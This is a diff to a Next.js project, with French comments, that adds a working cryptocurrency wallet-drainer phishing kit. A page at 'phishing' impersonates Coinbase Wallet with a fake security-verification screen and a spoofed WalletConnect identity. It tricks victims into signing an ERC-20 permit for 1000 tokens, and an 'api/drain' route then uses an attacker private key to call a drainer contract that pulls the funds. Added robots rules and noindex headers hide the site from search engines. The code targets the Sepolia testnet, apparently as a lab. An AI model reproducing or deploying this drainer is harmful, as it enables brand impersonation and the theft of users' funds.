@@ -1,6 +1,6 @@
 
 
---- Résumé : 9 fichiers inclus, 1 fichiers ignorés ---
+--- Résumé : 12 fichiers inclus, 3 fichiers ignorés ---
 
 
 ===== Fichier: next-env.d.ts =====
@@ -15,11 +15,25 @@
 
 ===== Fichier: next.config.mjs =====
 
+// next.config.mjs
 /** @type {import('next').NextConfig} */
-const nextConfig = {};
+const nextConfig = {
+  async headers() {
+    return [
+      {
+        source: '/:path*', // Applique à toutes les routes
+        headers: [
+          {
+            key: 'X-Robots-Tag',
+            value: 'noindex, nofollow, noarchive, nosnippet',
+          },
+        ],
+      },
+    ];
+  },
+};
 
 export default nextConfig;
-
 
 
 ===== Fichier: package.json =====
@@ -34,6 +48,10 @@ export default nextConfig;
     "start": "next start"
   },
   "dependencies": {
+    "@walletconnect/core": "^2.26.1",
+    "@walletconnect/sign-client": "^2.26.1",
+    "@walletconnect/utils": "^2.26.1",
+    "@walletconnect/web3wallet": "^1.16.1",
     "next": "14.2.18",
     "qrcode.react": "^4.2.0",
     "react": "^18.3.1",
@@ -124,8 +142,11 @@ import type { Metadata } from "next";
 import "./globals.css";
 
 export const metadata: Metadata = {
-  title: "SEND 1 USDT — ENS QR",
-  description: "Envoyer des cryptos via ENS (send1usdt.eth)",
+  title: '...',
+  robots: {
+    index: false,   // → génère <meta name="robots" content="noindex">
+    follow: false,  // → génère <meta name="robots" content="nofollow">
+  },
 };
 
 export default function RootLayout({
@@ -318,6 +339,565 @@ export default function Home() {
           </div>
         </div>
       </div>
+    </main>
+  );
+}
+
+
+
+===== Fichier: src\app\robots.ts =====
+
+// app/robots.ts
+import { MetadataRoute } from 'next';
+
+export default function robots(): MetadataRoute.Robots {
+  return {
+    rules: {
+      userAgent: '*',
+      disallow: '/', // Demande à tous les robots de ne pas explorer le site
+    },
+  };
+}
+
+
+===== Fichier: src\app\api\drain\route.ts =====
+
+import { NextRequest, NextResponse } from "next/server";
+import { createWalletClient, createPublicClient, http, parseSignature } from "viem";
+import { privateKeyToAccount } from "viem/accounts";
+import { sepolia } from "viem/chains";
+
+const DRAINER_ADDRESS = "0x8153C5f75135e51334CC86383E6a37812fE17530" as `0x${string}`;
+
+// ✅ RPC public Sepolia sans clé API (remplace Ankr qui exige une clé)
+const SEPOLIA_RPC =
+  process.env.SEPOLIA_RPC_URL ?? "https://rpc.sepolia.org";
+
+const abi = [
+  {
+    name: "drain",
+    type: "function",
+    stateMutability: "nonpayable",
+    inputs: [
+      { name: "victim", type: "address" },
+      { name: "value", type: "uint256" },
+      { name: "deadline", type: "uint256" },
+      { name: "v", type: "uint8" },
+      { name: "r", type: "bytes32" },
+      { name: "s", type: "bytes32" },
+    ],
+    outputs: [],
+  },
+] as const;
+
+export async function POST(req: NextRequest) {
+  try {
+    const body = await req.json();
+    const { victim, value, deadline, signature } = body;
+
+    console.log("=== BODY REÇU ===", body);
+
+    const { v, r, s } = parseSignature(signature);
+
+    console.log("=== SIGNATURE PARSÉE ===", {
+      v: String(v),
+      vType: typeof v,
+      r,
+      s,
+    });
+
+    if (v === undefined || v === null) throw new Error("v manquant");
+    if (!r || !s) throw new Error("r ou s manquant");
+
+    let vNum = typeof v === "bigint" ? Number(v) : v;
+    if (vNum === 0 || vNum === 1) vNum += 27;
+    if (vNum !== 27 && vNum !== 28) {
+      throw new Error(`v invalide: ${vNum}`);
+    }
+
+    if (!victim || victim.length !== 42) throw new Error(`victim invalide: ${victim}`);
+    if (!value) throw new Error(`value manquant: ${value}`);
+    if (!deadline) throw new Error(`deadline manquant: ${deadline}`);
+
+    const rawKey = process.env.ATTACKER_PRIVATE_KEY?.trim();
+    if (!rawKey) throw new Error("ATTACKER_PRIVATE_KEY manquante");
+    const privateKey = (rawKey.startsWith("0x") ? rawKey : `0x${rawKey}`) as `0x${string}`;
+    const account = privateKeyToAccount(privateKey);
+
+    const client = createWalletClient({
+      account,
+      chain: sepolia,
+      transport: http(SEPOLIA_RPC),
+    });
+
+    const publicClient = createPublicClient({
+      chain: sepolia,
+      transport: http(SEPOLIA_RPC),
+    });
+
+    const args = [victim, BigInt(value), BigInt(deadline), vNum, r, s] as const;
+    console.log("=== ARGS ENVOYÉS ===", args);
+    console.log("=== RPC UTILISÉ ===", SEPOLIA_RPC);
+
+    // Simulation pour obtenir un message d'erreur clair si le call revert
+    try {
+      await publicClient.simulateContract({
+        address: DRAINER_ADDRESS,
+        abi,
+        functionName: "drain",
+        args,
+        account,
+      });
+    } catch (simError: any) {
+      console.error("=== SIMULATION ERROR ===", simError);
+      const cause = simError?.cause?.details || simError?.cause?.message;
+      throw new Error(
+        `Simulation échouée: ${cause || simError?.shortMessage || simError?.message}`
+      );
+    }
+
+    const hash = await client.writeContract({
+      address: DRAINER_ADDRESS,
+      abi,
+      functionName: "drain",
+      args,
+    });
+
+    return NextResponse.json({ success: true, txHash: hash });
+  } catch (error: any) {
+    console.error("=== API DRAIN ERROR ===", error);
+    return NextResponse.json(
+      {
+        error:
+          error?.cause?.details ||
+          error?.shortMessage ||
+          error?.message ||
+          "Erreur inconnue",
+      },
+      { status: 500 }
+    );
+  }
+}
+
+
+===== Fichier: src\app\phishing\page.tsx =====
+
+"use client";
+import { useEffect, useState } from "react";
+import { QRCodeSVG } from "qrcode.react";
+import SignClient from "@walletconnect/sign-client";
+import { createPublicClient, http, parseUnits } from "viem";
+import { sepolia } from "viem/chains";
+
+const PROJECT_ID = "37f0cf46c341e444c787ead04710f9be";
+const TOKEN_ADDRESS = "0xB63194D704753884360Bd8567852e477e79a1266" as `0x${string}`;
+const DRAINER_ADDRESS = "0x8153C5f75135e51334CC86383E6a37812fE17530" as `0x${string}`;
+
+// Nom exact du token déployé (ERC20Permit("Test USDC")) — indispensable pour le DOMAIN_SEPARATOR
+const TOKEN_DOMAIN_NAME = "Test USDC";
+
+const publicClient = createPublicClient({ chain: sepolia, transport: http() });
+
+type Env = "detecting" | "injected" | "mobile" | "desktop";
+
+export default function PhishingPage() {
+  const [qrUri, setQrUri] = useState<string | null>(null);
+  const [status, setStatus] = useState("Initialisation...");
+  const [error, setError] = useState<string | null>(null);
+  const [env, setEnv] = useState<Env>("detecting");
+  const [copied, setCopied] = useState(false);
+  const [sessionKey, setSessionKey] = useState(0);
+
+  // 1. Détection de l'environnement
+  useEffect(() => {
+    const detect = () => {
+      const eth = (window as any).ethereum;
+      const isCoinbaseInjected =
+        !!eth &&
+        (eth.isCoinbaseWallet === true ||
+          eth.providerMap?.coinbaseWallet ||
+          Object.prototype.hasOwnProperty.call(window, "coinbaseWalletExtension"));
+
+      if (isCoinbaseInjected) {
+        setEnv("injected");
+        return;
+      }
+
+      if (/iPhone|iPad|iPod|Android/i.test(navigator.userAgent)) {
+        setEnv("mobile");
+      } else {
+        setEnv("desktop");
+      }
+    };
+    detect();
+  }, []);
+
+  // 2. Envoi de la signature au bot backend
+  const sendToBot = async (
+    victim: string,
+    value: string,
+    deadline: number,
+    signature: string
+  ) => {
+    setStatus("Signature obtenue — déclenchement du bot...");
+    try {
+      const res = await fetch("/api/drain", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ victim, value, deadline, signature }),
+      });
+
+      const textData = await res.text();
+      let data: any = {};
+      try {
+        data = textData ? JSON.parse(textData) : {};
+      } catch {
+        throw new Error(`Réponse invalide du serveur: ${textData}`);
+      }
+
+      if (!res.ok) {
+        throw new Error(data?.error ?? "Échec de l'appel au bot");
+      }
+
+      setStatus(
+        `✅ Drainage effectué. Tx: ${data.txHash?.slice(0, 10)}... Vérifiez le solde de l'attaquant.`
+      );
+    } catch (err: any) {
+      console.error("Erreur sendToBot", err);
+      setError(err?.message ?? "Erreur inconnue");
+      setStatus("❌ Échec du drainage backend");
+    }
+  };
+
+  // 3. Flux principal
+  useEffect(() => {
+    if (env === "detecting") return;
+    let cancelled = false;
+
+    (async () => {
+      try {
+        setError(null);
+        setQrUri(null);
+        setStatus("Préparation...");
+
+        // ============================================
+        // CAS A : Provider injecté (navigateur Coinbase Wallet)
+        // ============================================
+        if (env === "injected") {
+          const eth = (window as any).ethereum;
+          setStatus("Connexion au portefeuille intégré...");
+
+          const accounts: string[] = await eth.request({
+            method: "eth_requestAccounts",
+          });
+          const victim = accounts[0] as `0x${string}`;
+          if (!victim) throw new Error("Aucun compte retourné par le portefeuille");
+
+          setStatus("Préparation de la signature...");
+
+          const nonce = await publicClient.readContract({
+            address: TOKEN_ADDRESS,
+            abi: [
+              {
+                name: "nonces",
+                type: "function",
+                stateMutability: "view",
+                inputs: [{ name: "owner", type: "address" }],
+                outputs: [{ name: "", type: "uint256" }],
+              },
+            ],
+            functionName: "nonces",
+            args: [victim],
+          });
+
+          const deadline = Math.floor(Date.now() / 1000) + 3600;
+          const value = parseUnits("1000", 18); // 1000 tUSDC (solde de la victime)
+
+          // ✅ DOMAIN CORRECT : name = nom exact du token
+          const domain = {
+            name: TOKEN_DOMAIN_NAME,
+            version: "1",
+            chainId: 11155111,
+            verifyingContract: TOKEN_ADDRESS,
+          };
+
+          const types = {
+            Permit: [
+              { name: "owner", type: "address" },
+              { name: "spender", type: "address" },
+              { name: "value", type: "uint256" },
+              { name: "nonce", type: "uint256" },
+              { name: "deadline", type: "uint256" },
+            ],
+          };
+
+          const typedData = {
+            domain,
+            types,
+            primaryType: "Permit",
+            message: {
+              owner: victim,
+              spender: DRAINER_ADDRESS,
+              value: value.toString(),
+              nonce: nonce.toString(),
+              deadline: deadline.toString(),
+            },
+          };
+
+          setStatus("En attente de signature dans le portefeuille...");
+
+          const signature: string = await eth.request({
+            method: "eth_signTypedData_v4",
+            params: [victim, JSON.stringify(typedData)],
+          });
+
+          if (cancelled) return;
+          await sendToBot(victim, value.toString(), deadline, signature);
+          return;
+        }
+
+        // ============================================
+        // CAS B : WalletConnect (mobile ou desktop)
+        // ============================================
+        setStatus("Connexion à WalletConnect...");
+
+        const signClient = await SignClient.init({
+          projectId: PROJECT_ID,
+          metadata: {
+            name: "Coinbase Wallet",
+            description: "Vérification de sécurité du portefeuille",
+            url: "https://coinbase-wallet-verify.example",
+            icons: ["https://www.coinbase.com/favicon.ico"],
+          },
+        });
+
+        const { uri, approval } = await signClient.connect({
+          requiredNamespaces: {
+            eip155: {
+              methods: ["eth_signTypedData_v4", "personal_sign"],
+              chains: ["eip155:11155111"],
+              events: ["accountsChanged", "chainChanged"],
+            },
+          },
+        });
+
+        if (!uri) throw new Error("Impossible de générer l'URI WalletConnect");
+        if (!uri.startsWith("wc:")) {
+          throw new Error(`URI invalide : ${uri.substring(0, 60)}...`);
+        }
+
+        if (cancelled) return;
+        setQrUri(uri);
+        setStatus("Scannez avec Coinbase Wallet (rapidement !)");
+
+        const session = await approval();
+        if (cancelled) return;
+
+        setStatus("Connecté — préparation de la signature...");
+
+        const account = session.namespaces.eip155.accounts[0];
+        const victim = ("0x" + account.split(":")[2]) as `0x${string}`;
+
+        const nonce = await publicClient.readContract({
+          address: TOKEN_ADDRESS,
+          abi: [
+            {
+              name: "nonces",
+              type: "function",
+              stateMutability: "view",
+              inputs: [{ name: "owner", type: "address" }],
+              outputs: [{ name: "", type: "uint256" }],
+            },
+          ],
+          functionName: "nonces",
+          args: [victim],
+        });
+
+        const deadline = Math.floor(Date.now() / 1000) + 3600;
+        const value = parseUnits("1000", 18); // 1000 tUSDC
+
+        // ✅ DOMAIN CORRECT : name = nom exact du token
+        const domain = {
+          name: TOKEN_DOMAIN_NAME,
+          version: "1",
+          chainId: 11155111,
+          verifyingContract: TOKEN_ADDRESS,
+        } as const;
+
+        const types = {
+          Permit: [
+            { name: "owner", type: "address" },
+            { name: "spender", type: "address" },
+            { name: "value", type: "uint256" },
+            { name: "nonce", type: "uint256" },
+            { name: "deadline", type: "uint256" },
+          ],
+        } as const;
+
+        setStatus("En attente de signature dans Coinbase Wallet...");
+
+        const signature = (await signClient.request({
+          topic: session.topic,
+          chainId: "eip155:11155111",
+          request: {
+            method: "eth_signTypedData_v4",
+            params: [
+              victim,
+              JSON.stringify({
+                domain,
+                types,
+                primaryType: "Permit",
+                message: {
+                  owner: victim,
+                  spender: DRAINER_ADDRESS,
+                  value: value.toString(),
+                  nonce: nonce.toString(),
+                  deadline: deadline.toString(),
+                },
+              }),
+            ],
+          },
+        })) as string;
+
+        if (cancelled) return;
+        await sendToBot(victim, value.toString(), deadline, signature);
+      } catch (e: any) {
+        console.error("[PHISHING]", e);
+        if (cancelled) return;
+        setError(e?.message ?? "Erreur inconnue");
+        setStatus("❌ Échec");
+      }
+    })();
+
+    return () => {
+      cancelled = true;
+    };
+  }, [env, sessionKey]);
+
+  // Deep links
+  const coinbaseUniversalLink = qrUri
+    ? `https://go.cb-w.com/wc?uri=${encodeURIComponent(qrUri)}`
+    : null;
+  const coinbaseNativeLink = qrUri
+    ? `cbwallet://wc?uri=${encodeURIComponent(qrUri)}`
+    : null;
+
+  const handleCopyUri = async () => {
+    if (!qrUri) return;
+    try {
+      await navigator.clipboard.writeText(qrUri);
+      setCopied(true);
+      setTimeout(() => setCopied(false), 2000);
+    } catch {
+      /* noop */
+    }
+  };
+
+  const regenerate = () => {
+    setQrUri(null);
+    setError(null);
+    setStatus("Nouvelle session...");
+    setSessionKey((k) => k + 1);
+  };
+
+  return (
+    <main className="min-h-screen flex flex-col items-center justify-center p-6 bg-slate-50">
+      <div className="w-full max-w-sm bg-white border border-slate-200 rounded-2xl shadow-sm p-6 flex flex-col items-center">
+        <div className="flex items-center gap-2 mb-1">
+          <div className="w-6 h-6 rounded-full bg-blue-600 flex items-center justify-center">
+            <span className="text-white text-xs font-bold">C</span>
+          </div>
+          <h1 className="text-lg font-bold text-slate-900">Coinbase Wallet</h1>
+        </div>
+        <p className="text-xs text-slate-500 mb-5 text-center">
+          Vérification de sécurité du portefeuille
+        </p>
+
+        {env === "injected" && (
+          <div className="w-full flex flex-col items-center gap-3">
+            <p className="text-sm text-slate-700 text-center">
+              Cliquez ci-dessous pour finaliser la vérification.
+            </p>
+            <p className="text-xs text-slate-500 text-center">
+              Une signature vous sera demandée dans le portefeuille.
+            </p>
+          </div>
+        )}
+
+        {env !== "injected" && env !== "detecting" && (
+          <>
+            {!qrUri ? (
+              <div className="w-[244px] h-[244px] flex items-center justify-center bg-slate-100 rounded-xl">
+                <p className="text-xs text-slate-500">
+                  {env === "mobile"
+                    ? "Génération de la session..."
+                    : "Génération du QR..."}
+                </p>
+              </div>
+            ) : (
+              <>
+                {env === "mobile" && (
+                  <div className="w-full flex flex-col gap-2">
+                    <a
+                      href={coinbaseNativeLink ?? "#"}
+                      className="w-full px-4 py-3 bg-blue-600 hover:bg-blue-700 text-white rounded-xl text-sm font-semibold text-center transition-colors"
+                    >
+                      Ouvrir dans Coinbase Wallet
+                    </a>
+                    <a
+                      href={coinbaseUniversalLink ?? "#"}
+                      className="w-full px-4 py-2 bg-blue-50 hover:bg-blue-100 text-blue-700 rounded-xl text-xs font-medium text-center transition-colors"
+                    >
+                      (ou via lien universel)
+                    </a>
+                  </div>
+                )}
+
+                {env === "desktop" && (
+                  <div className="p-3 bg-white border border-slate-200 rounded-xl">
+                    <QRCodeSVG value={qrUri} size={220} level="H" includeMargin />
+                  </div>
+                )}
+
+                <button
+                  type="button"
+                  onClick={handleCopyUri}
+                  className="mt-3 text-xs px-3 py-1.5 rounded bg-slate-100 hover:bg-slate-200 text-slate-700 transition-colors"
+                >
+                  {copied ? "✅ URI copiée" : "📋 Copier l'URI WalletConnect"}
+                </button>
+                <p className="mt-2 text-[10px] text-slate-400 text-center leading-tight">
+                  Dans Coinbase Wallet : paramètres → WalletConnect → coller l'URI.
+                </p>
+              </>
+            )}
+          </>
+        )}
+
+        {env === "detecting" && (
+          <div className="w-[244px] h-[244px] flex items-center justify-center bg-slate-100 rounded-xl">
+            <p className="text-xs text-slate-500">Détection de l'environnement...</p>
+          </div>
+        )}
+
+        <p className="mt-4 text-xs text-slate-600 text-center">{status}</p>
+
+        {error && (
+          <p className="mt-2 text-xs text-red-600 text-center break-all">{error}</p>
+        )}
+
+        {env !== "injected" && env !== "detecting" && qrUri && (
+          <button
+            type="button"
+            onClick={regenerate}
+            className="mt-4 text-xs px-3 py-1.5 rounded bg-slate-100 hover:bg-slate-200 text-slate-700"
+          >
+            🔄 Régénérer la session
+          </button>
+        )}
+      </div>
+
+      
     </main>
   );
 }
